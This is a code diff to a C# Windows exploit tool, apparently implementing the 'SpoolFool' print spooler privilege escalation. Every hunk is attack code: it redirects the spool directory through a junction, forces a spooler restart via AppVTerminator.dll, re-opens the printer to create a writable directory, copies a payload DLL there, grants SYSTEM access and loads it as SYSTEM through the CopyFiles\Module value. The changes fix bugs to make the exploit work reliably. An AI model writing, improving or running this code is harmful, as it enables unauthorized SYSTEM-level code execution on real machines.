@@ -694,8 +694,18 @@ NOTES
     [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
     static extern bool ClosePrinter(IntPtr hPrinter);
 
-    [DllImport("winspool.drv", SetLastError = true)]
-    static extern int SetPrinterDataEx(IntPtr hPrinter, string pKeyName, string pValueName, int Type, string pData, int cbData);
+    [DllImport("winspool.drv", CharSet = CharSet.Unicode, SetLastError = true)]
+    static extern int SetPrinterDataEx(IntPtr hPrinter, string pKeyName, string pValueName, int Type, byte[] pData, int cbData);
+
+    // SetPrinterDataEx expects pData as raw bytes and cbData as the BYTE count
+    // (for REG_SZ: UTF-16 + null terminator). Passing a `string` with char-count
+    // cbData silently truncates the value to half length, which breaks the
+    // CopyFiles\Module DLL path. Encode explicitly and pass the true byte count.
+    static int SetPrinterDataSz(IntPtr h, string key, string val, string data)
+    {
+        byte[] b = System.Text.Encoding.Unicode.GetBytes(data + "\0");
+        return SetPrinterDataEx(h, key, val, REG_SZ, b, b.Length);
+    }
 
     [DllImport("winspool.drv", CharSet = CharSet.Unicode)]
     static extern bool GetPrinterDriverDirectory(string pName, string pEnv, int Level, System.Text.StringBuilder outPath, int bufferSize, ref int Bytes);
@@ -782,7 +792,7 @@ NOTES
             if (!Directory.Exists(targetDir))
             {
                 Directory.CreateDirectory(baseDir);
-                int r = SetPrinterDataEx(hPrinter, "\\", "SpoolDirectory", REG_SZ, linkDir, linkDir.Length);
+                int r = SetPrinterDataSz(hPrinter, "\\", "SpoolDirectory", linkDir);
                 if (r != 0)
                 {
                     Say($"  [-] SetPrinterDataEx(SpoolDirectory) failed (0x{r:X8}).");
@@ -802,9 +812,31 @@ NOTES
 
                 // restart the spooler (AppVTerminator -> TerminateProcess -> SCM restart)
                 const string terminator = @"C:\Windows\System32\AppVTerminator.dll";
-                SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, terminator, terminator.Length);
+                SetPrinterDataSz(hPrinter, "CopyFiles\\", "Module", terminator);
                 Say("  [*] forcing spooler restart (AppVTerminator) ...");
-                if (!WaitForSpoolerRestart(90000))
+
+                // The reference PoC re-opens the printer in a loop after the crash: that
+                // OpenPrinter call is the trigger that makes the spooler run
+                // BuildPrinterInfo, which creates the spool directory (through the UNC
+                // path + junction). The service status flips to Running *before* the
+                // printer is (lazily) initialized, so passively polling for the dir is
+                // not enough -- we must actively open the printer to drive it.
+                IntPtr reopened = IntPtr.Zero;
+                var reopenDefaults = new PRINTER_DEFAULTS { pDatatype = null, pDevMode = IntPtr.Zero, DesiredAccess = PRINTER_ALL_ACCESS };
+                bool restarted = false;
+                int waited = 0;
+                while (waited < 90000)
+                {
+                    System.Threading.Thread.Sleep(2000);
+                    waited += 2000;
+                    if (OpenPrinter(printerName, out reopened, ref reopenDefaults) && reopened != IntPtr.Zero)
+                    {
+                        hPrinter = reopened;
+                        restarted = true;
+                        break;
+                    }
+                }
+                if (!restarted)
                 {
                     Say("  [-] spooler did not come back up.");
                     CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
@@ -812,25 +844,44 @@ NOTES
                 }
                 Say("  [+] spooler restarted");
 
-                // Poll for the spooler to finish initializing (BuildPrinterInfo creates
-                // the spool directory AFTER the service status flips to Running).
-                if (!WaitForDir(targetDir, 30000))
+                // BuildPrinterInfo runs synchronously inside the OpenPrinter that
+                // succeeded above; give it a beat, then confirm the subdir exists.
+                if (!WaitForDir(targetDir, 15000))
                 {
                     Say("  [-] writable subdir was not created (patch likely present).");
                     CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
                     return XResult.Blocked;
                 }
                 Say($"  [+] writable subdir created: {targetDir}");
-
-                // re-open the printer (handle went stale across the restart)
-                defaults = new PRINTER_DEFAULTS { pDatatype = null, pDevMode = IntPtr.Zero, DesiredAccess = PRINTER_ALL_ACCESS };
-                OpenPrinter(printerName, out hPrinter, ref defaults);
             }
 
             // ---- copy payload DLL into the writable subdir and load it as SYSTEM ----
             File.Copy(PayloadPath, targetDll, true);
+            if (!File.Exists(targetDll))
+            {
+                Say("  [-] failed to copy payload DLL into the writable subdir.");
+                CleanupSpoolFool(hPrinter, createdPrinter, baseDir, targetDir, targetDll);
+                return XResult.Error;
+            }
+
+            // Grant SYSTEM read+execute on the DLL: it was copied by this (admin)
+            // process, and the spooler (SYSTEM) must be able to load it. Matches the
+            // reference PoC, which does the same before setting CopyFiles\Module.
+            try
+            {
+                var fs = File.GetAccessControl(targetDll);
+                fs.AddAccessRule(new System.Security.AccessControl.FileSystemAccessRule(
+                    @"NT AUTHORITY\SYSTEM",
+                    System.Security.AccessControl.FileSystemRights.ReadAndExecute,
+                    System.Security.AccessControl.AccessControlType.Allow));
+                File.SetAccessControl(targetDll, fs);
+            }
+            catch (Exception aclEx) { Say($"  [!] ACL grant on payload DLL failed: {aclEx.Message}"); }
+
             Say($"  [*] loading payload DLL as SYSTEM: {targetDll}");
-            SetPrinterDataEx(hPrinter, "CopyFiles\\", "Module", REG_SZ, targetDll, targetDll.Length);
+            int loadRc = SetPrinterDataSz(hPrinter, "CopyFiles\\", "Module", targetDll);
+            if (loadRc != 0)
+                Say($"  [-] SetPrinterDataEx(CopyFiles\\Module) failed (0x{loadRc:X8}).");
 
             bool ran;
             if (detached)
